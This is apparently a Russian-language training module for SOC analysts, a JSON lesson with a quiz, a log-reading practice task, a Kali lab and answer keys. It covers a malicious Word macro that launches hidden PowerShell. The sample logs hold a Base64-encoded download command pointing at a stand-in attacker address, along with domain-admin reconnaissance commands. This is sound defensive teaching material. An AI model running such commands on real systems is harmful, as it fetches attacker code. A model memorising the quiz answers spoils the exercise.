@@ -1,0 +1,379 @@
+{
+  "quiz": [
+    {
+      "id": "pr-word",
+      "question": "Почему WINWORD.EXE → powershell.exe подозрительно?",
+      "options": [
+        {
+          "text": "Word не должен запускать командную строку",
+          "why": "Так выглядит вредоносный макрос"
+        },
+        {
+          "text": "PowerShell всегда вредоносен",
+          "why": "Им весь день пользуются администраторы"
+        },
+        {
+          "text": "Word нельзя запускать из Outlook",
+          "why": "Открыть вложение из почты — обычное дело"
+        }
+      ],
+      "answer": 0
+    },
+    {
+      "id": "pr-empty",
+      "question": "В 4688 пустое поле CommandLine. Почему?",
+      "options": [
+        {
+          "text": "Запись командной строки не включена",
+          "why": "По умолчанию Windows её не пишет"
+        },
+        {
+          "text": "Программу запустили без имени",
+          "why": "Имя есть в NewProcessName"
+        },
+        {
+          "text": "Злоумышленник стёр поле",
+          "why": "Поле пустое у всех, пока не включена политика"
+        }
+      ],
+      "answer": 0
+    },
+    {
+      "id": "pr-b64",
+      "question": "Что делать со строкой после -EncodedCommand?",
+      "options": [
+        {
+          "text": "Декодировать в Kali и прочитать",
+          "why": "Это текст в Base64, чтение безопасно"
+        },
+        {
+          "text": "Запустить в PowerShell и посмотреть",
+          "why": "Так вы выполните чужую команду"
+        },
+        {
+          "text": "Пропустить: без ключа её не прочесть",
+          "why": "Base64 — не шифр, ключ не нужен"
+        }
+      ],
+      "answer": 0
+    },
+    {
+      "id": "pr-parent",
+      "question": "svchost.exe запустил powershell.exe -File C:\\Admin\\backup.ps1 ровно в 07:00. Вывод?",
+      "options": [
+        {
+          "text": "Похоже на плановое задание, сверить с администратором",
+          "why": "svchost запускает планировщик, время ровное"
+        },
+        {
+          "text": "Точно взлом, изолировать сервер",
+          "why": "Доказательств нет, а простой сервера дорог"
+        },
+        {
+          "text": "Закрыть без проверки",
+          "why": "Скрипт стоит хотя бы один раз сверить"
+        }
+      ],
+      "answer": 0
+    }
+  ],
+  "practice": [
+    {
+      "type": "order",
+      "id": "pr-order",
+      "title": "От письма до разведки",
+      "intro": "Расставьте события заражения по порядку.",
+      "items": [
+        {
+          "text": "OUTLOOK.EXE открыл WINWORD.EXE",
+          "why": "Открыли вложение из письма"
+        },
+        {
+          "text": "WINWORD.EXE запустил powershell.exe",
+          "why": "Сработал макрос в документе"
+        },
+        {
+          "text": "powershell.exe скачал файл с 203.0.113.80",
+          "why": "Команда была спрятана в Base64"
+        },
+        {
+          "text": "powershell.exe запустил whoami",
+          "why": "Кто я и какие у меня права"
+        },
+        {
+          "text": "powershell.exe запустил net group \"Domain Admins\"",
+          "why": "Ищет, чью запись украсть дальше"
+        }
+      ]
+    },
+    {
+      "type": "events",
+      "id": "pr-events",
+      "title": "Запуски программ, 4688",
+      "intro": "Найдите цепочку от письма до командной строки. Попробуйте поиск по слову powershell. Время в UTC.",
+      "rows": [
+        {
+          "time": "06:11:05",
+          "event": 4688,
+          "host": "WS-05",
+          "title": "explorer.exe → OUTLOOK.EXE",
+          "fields": {
+            "SubjectUserName": "orlova",
+            "ParentProcessName": "C:\\Windows\\explorer.exe",
+            "NewProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE",
+            "CommandLine": "OUTLOOK.EXE"
+          }
+        },
+        {
+          "time": "06:12:31",
+          "event": 4688,
+          "host": "WS-05",
+          "title": "OUTLOOK.EXE → WINWORD.EXE",
+          "fields": {
+            "SubjectUserName": "orlova",
+            "ParentProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE",
+            "NewProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+            "CommandLine": "WINWORD.EXE /n \"Schet_1207.docm\""
+          }
+        },
+        {
+          "time": "06:12:58",
+          "event": 4688,
+          "host": "WS-05",
+          "title": "WINWORD.EXE → powershell.exe",
+          "fields": {
+            "SubjectUserName": "orlova",
+            "ParentProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+            "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "CommandLine": "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAAaAB0AHQAcAA6AC8ALwAyADAAMwAuADAALgAxADEAMwAuADgAMAAvAHUALgB0AHgAdAAgAC0ATwB1AHQARgBpAGwAZQAgAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAdQAuAHQAeAB0AA=="
+          }
+        },
+        {
+          "time": "06:13:20",
+          "event": 4688,
+          "host": "WS-05",
+          "title": "powershell.exe → whoami.exe",
+          "fields": {
+            "SubjectUserName": "orlova",
+            "ParentProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "NewProcessName": "C:\\Windows\\System32\\whoami.exe",
+            "CommandLine": "whoami /groups"
+          }
+        },
+        {
+          "time": "06:13:24",
+          "event": 4688,
+          "host": "WS-05",
+          "title": "powershell.exe → net.exe",
+          "fields": {
+            "SubjectUserName": "orlova",
+            "ParentProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "NewProcessName": "C:\\Windows\\System32\\net.exe",
+            "CommandLine": "net group \"Domain Admins\" /domain"
+          }
+        },
+        {
+          "time": "06:20:00",
+          "event": 4688,
+          "host": "WS-07",
+          "title": "explorer.exe → firefox.exe",
+          "fields": {
+            "SubjectUserName": "gromov",
+            "ParentProcessName": "C:\\Windows\\explorer.exe",
+            "NewProcessName": "C:\\Program Files\\Mozilla Firefox\\firefox.exe",
+            "CommandLine": "firefox.exe"
+          }
+        },
+        {
+          "time": "07:00:00",
+          "event": 4688,
+          "host": "SRV-FILES",
+          "title": "svchost.exe → powershell.exe",
+          "fields": {
+            "SubjectUserName": "SYSTEM",
+            "ParentProcessName": "C:\\Windows\\System32\\svchost.exe",
+            "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "CommandLine": "powershell.exe -File C:\\Admin\\backup.ps1"
+          }
+        },
+        {
+          "time": "07:15:44",
+          "event": 4688,
+          "host": "WS-07",
+          "title": "explorer.exe → EXCEL.EXE",
+          "fields": {
+            "SubjectUserName": "gromov",
+            "ParentProcessName": "C:\\Windows\\explorer.exe",
+            "NewProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+            "CommandLine": "EXCEL.EXE \"ostatki.xlsx\""
+          }
+        }
+      ],
+      "questions": [
+        {
+          "id": "pr-ev-ps",
+          "question": "PowerShell запускался дважды. Какой запуск опасен?",
+          "options": [
+            {
+              "text": "На WS-05: родитель — Word, окно скрыто",
+              "why": "Офисная программа, скрытое окно и Base64 сразу"
+            },
+            {
+              "text": "На SRV-FILES: от имени SYSTEM",
+              "why": "Это плановая копия: скрипт из папки администратора, ровно 07:00"
+            },
+            {
+              "text": "Оба одинаково",
+              "why": "Родители и параметры у них разные"
+            }
+          ],
+          "answer": 0
+        },
+        {
+          "id": "pr-ev-doc",
+          "question": "Какой документ стал началом?",
+          "options": [
+            {
+              "text": "Schet_1207.docm",
+              "why": "Буква m в .docm значит, что внутри есть макросы"
+            },
+            {
+              "text": "ostatki.xlsx",
+              "why": "Его открыл Громов, и ничего не запустилось"
+            },
+            {
+              "text": "backup.ps1",
+              "why": "Это скрипт администратора"
+            }
+          ],
+          "answer": 0
+        }
+      ]
+    }
+  ],
+  "lab": {
+    "intro": "## Читаем спрятанную команду\n\n```flow\nCommandLine | Длинная строка после -EncodedCommand\nbase64 -d | Возвращает байты\niconv -f UTF-16LE | Возвращает обычный текст\n```\n\nВсё происходит в вашей Kali. Вы **читаете** команду, а не выполняете.\n\n## Ситуация\n\nВ `proc.json` лежат события 4688. На `WS-05` Word запустил PowerShell. Строку Base64 вам уже вынесли в файл `cmd.b64`. Узнайте, что хотел сделать макрос, и опишите это одной фразой для карточки.",
+    "scenario": {
+      "user": "kali",
+      "host": "kali",
+      "cwd": "/home/kali/case",
+      "files": {
+        "/home/kali/Desktop/": "",
+        "/home/kali/Documents/": "",
+        "/home/kali/Downloads/": "",
+        "/home/kali/case/proc.json": "{\"TimeCreated\":\"2026-12-22T06:11:05Z\",\"EventID\":4688,\"Computer\":\"WS-05\",\"SubjectUserName\":\"orlova\",\"ParentProcessName\":\"C:\\\\Windows\\\\explorer.exe\",\"NewProcessName\":\"C:\\\\Program Files\\\\Microsoft Office\\\\root\\\\Office16\\\\OUTLOOK.EXE\",\"CommandLine\":\"OUTLOOK.EXE\"}\n{\"TimeCreated\":\"2026-12-22T06:12:31Z\",\"EventID\":4688,\"Computer\":\"WS-05\",\"SubjectUserName\":\"orlova\",\"ParentProcessName\":\"C:\\\\Program Files\\\\Microsoft Office\\\\root\\\\Office16\\\\OUTLOOK.EXE\",\"NewProcessName\":\"C:\\\\Program Files\\\\Microsoft Office\\\\root\\\\Office16\\\\WINWORD.EXE\",\"CommandLine\":\"WINWORD.EXE /n \\\"Schet_1207.docm\\\"\"}\n{\"TimeCreated\":\"2026-12-22T06:12:58Z\",\"EventID\":4688,\"Computer\":\"WS-05\",\"SubjectUserName\":\"orlova\",\"ParentProcessName\":\"C:\\\\Program Files\\\\Microsoft Office\\\\root\\\\Office16\\\\WINWORD.EXE\",\"NewProcessName\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"CommandLine\":\"powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAAaAB0AHQAcAA6AC8ALwAyADAAMwAuADAALgAxADEAMwAuADgAMAAvAHUALgB0AHgAdAAgAC0ATwB1AHQARgBpAGwAZQAgAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAdQAuAHQAeAB0AA==\"}\n{\"TimeCreated\":\"2026-12-22T06:13:20Z\",\"EventID\":4688,\"Computer\":\"WS-05\",\"SubjectUserName\":\"orlova\",\"ParentProcessName\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"NewProcessName\":\"C:\\\\Windows\\\\System32\\\\whoami.exe\",\"CommandLine\":\"whoami /groups\"}\n{\"TimeCreated\":\"2026-12-22T06:13:24Z\",\"EventID\":4688,\"Computer\":\"WS-05\",\"SubjectUserName\":\"orlova\",\"ParentProcessName\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"NewProcessName\":\"C:\\\\Windows\\\\System32\\\\net.exe\",\"CommandLine\":\"net group \\\"Domain Admins\\\" /domain\"}\n{\"TimeCreated\":\"2026-12-22T06:20:00Z\",\"EventID\":4688,\"Computer\":\"WS-07\",\"SubjectUserName\":\"gromov\",\"ParentProcessName\":\"C:\\\\Windows\\\\explorer.exe\",\"NewProcessName\":\"C:\\\\Program Files\\\\Mozilla Firefox\\\\firefox.exe\",\"CommandLine\":\"firefox.exe\"}\n{\"TimeCreated\":\"2026-12-22T07:00:00Z\",\"EventID\":4688,\"Computer\":\"SRV-FILES\",\"SubjectUserName\":\"SYSTEM\",\"ParentProcessName\":\"C:\\\\Windows\\\\System32\\\\svchost.exe\",\"NewProcessName\":\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"CommandLine\":\"powershell.exe -File C:\\\\Admin\\\\backup.ps1\"}\n{\"TimeCreated\":\"2026-12-22T07:15:44Z\",\"EventID\":4688,\"Computer\":\"WS-07\",\"SubjectUserName\":\"gromov\",\"ParentProcessName\":\"C:\\\\Windows\\\\explorer.exe\",\"NewProcessName\":\"C:\\\\Program Files\\\\Microsoft Office\\\\root\\\\Office16\\\\EXCEL.EXE\",\"CommandLine\":\"EXCEL.EXE \\\"ostatki.xlsx\\\"\"}",
+        "/home/kali/case/cmd.b64": "SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAAaAB0AHQAcAA6AC8ALwAyADAAMwAuADAALgAxADEAMwAuADgAMAAvAHUALgB0AHgAdAAgAC0ATwB1AHQARgBpAGwAZQAgAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAFwAdQAuAHQAeAB0AA=="
+      }
+    },
+    "missions": [
+      {
+        "id": "w4-pairs",
+        "task": "Покажите для WS-05 цепочку: родитель и программа.",
+        "hint": "select(.Computer == \"WS-05\") | [.ParentProcessName, .NewProcessName] | @tsv",
+        "solution": "jq -r 'select(.Computer == \"WS-05\") | [.ParentProcessName, .NewProcessName] | @tsv' proc.json",
+        "check": {
+          "match": "WINWORD\\.EXE\\t[^\\n]*powershell\\.exe"
+        },
+        "why": "Третья строка: Word запустил PowerShell. С этого места начинается инцидент.",
+        "repeat": true
+      },
+      {
+        "id": "w4-word",
+        "task": "Отберите события, где родитель — WINWORD, и покажите CommandLine.",
+        "hint": "(.ParentProcessName | test(\"WINWORD\"))",
+        "solution": "jq -r 'select(.ParentProcessName | test(\"WINWORD\")) | .CommandLine' proc.json",
+        "check": {
+          "match": "^powershell\\.exe -NoProfile -WindowStyle Hidden -EncodedCommand"
+        },
+        "why": "Скрытое окно и закодированная команда. Честной программе прятаться незачем.",
+        "repeat": true
+      },
+      {
+        "id": "w4-b64",
+        "task": "Раскодируйте cmd.b64.",
+        "hint": "base64 -d cmd.b64 | iconv -f UTF-16LE -t UTF-8",
+        "solution": "base64 -d cmd.b64 | iconv -f UTF-16LE -t UTF-8",
+        "check": {
+          "command": "iconv",
+          "out": "Invoke-WebRequest http://203.0.113.80/u.txt -OutFile C:\\Users\\Public\\u.txt"
+        },
+        "why": "Скачать u.txt с 203.0.113.80 и положить в C:\\Users\\Public. Туда может писать любой пользователь, поэтому папку любят злоумышленники.",
+        "repeat": true
+      },
+      {
+        "id": "w4-ioc",
+        "task": "Достаньте из этой команды только адрес.",
+        "hint": "Добавьте в конец grep -oE и шаблон IP-адреса.",
+        "solution": "base64 -d cmd.b64 | iconv -f UTF-16LE -t UTF-8 | grep -oE \"[0-9]+\\.[0-9]+\\.[0-9]+\\.[0-9]+\"",
+        "check": {
+          "match": "^203\\.0\\.113\\.80$"
+        },
+        "why": "Это индикатор (IOC). Его проверяют по всей сети: не ходил ли туда кто-то ещё."
+      },
+      {
+        "id": "w4-child",
+        "task": "Что делал сам PowerShell? Покажите CommandLine событий, где родитель — powershell.",
+        "hint": "test(\"powershell\")",
+        "solution": "jq -r 'select(.ParentProcessName | test(\"powershell\")) | .CommandLine' proc.json",
+        "check": {
+          "match": "^whoami /groups\\nnet group"
+        },
+        "why": "Разведка: свои права и список администраторов домена. Передаём на L2, WS-05 предлагаем изолировать."
+      }
+    ]
+  },
+  "explain": {
+    "prompt": "Word запустил PowerShell с -EncodedCommand. Как вы это разберёте?",
+    "reference": "Word не должен запускать командную строку, это похоже на вредоносный макрос. По событию 4688 смотрю родителя, пользователя и командную строку. Строку после -EncodedCommand декодирую в Kali: base64 -d, потом iconv из UTF-16LE. Команду не запускаю. Из текста беру индикаторы: адрес и имя файла — и ищу их на других компьютерах. Затем смотрю, что запустил сам PowerShell. Предлагаю изолировать компьютер и передаю на L2.",
+    "checklist": [
+      "Родитель Word — главный признак",
+      "base64 -d и iconv, без запуска",
+      "Индикаторы искать по всей сети",
+      "Посмотреть дочерние процессы"
+    ]
+  },
+  "vm": {
+    "system": "Windows, программа PowerShell",
+    "steps": [
+      {
+        "command": "Get-Process | Sort-Object CPU -Descending | Select-Object -First 5",
+        "look": "Пять самых занятых процессов. Похоже на ps aux --sort=-%cpu."
+      },
+      {
+        "command": "Get-CimInstance Win32_Process | Select-Object ProcessId, ParentProcessId, Name -First 10",
+        "look": "Процессы и номера родителей. Найдите explorer.exe и тех, кого он запустил."
+      },
+      {
+        "command": "[Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('Get-Date'))",
+        "look": "Так получают Base64 для -EncodedCommand. Unicode здесь и есть UTF-16LE. Проверьте строку в Kali."
+      }
+    ]
+  },
+  "sources": [
+    {
+      "title": "Microsoft: событие 4688",
+      "url": "https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4688"
+    },
+    {
+      "title": "Microsoft: параметры powershell.exe",
+      "url": "https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_powershell_exe"
+    },
+    {
+      "title": "Microsoft: журналы PowerShell, 4104",
+      "url": "https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging_windows"
+    },
+    {
+      "title": "MITRE ATT&CK T1059.001: PowerShell",
+      "url": "https://attack.mitre.org/techniques/T1059/001/"
+    },
+    {
+      "title": "MITRE ATT&CK T1204.002: Malicious File",
+      "url": "https://attack.mitre.org/techniques/T1204/002/"
+    },
+    {
+      "title": "Linux man: iconv",
+      "url": "https://man7.org/linux/man-pages/man1/iconv.1.html"
+    }
+  ],
+  "checked": "2026-12-25"
+}
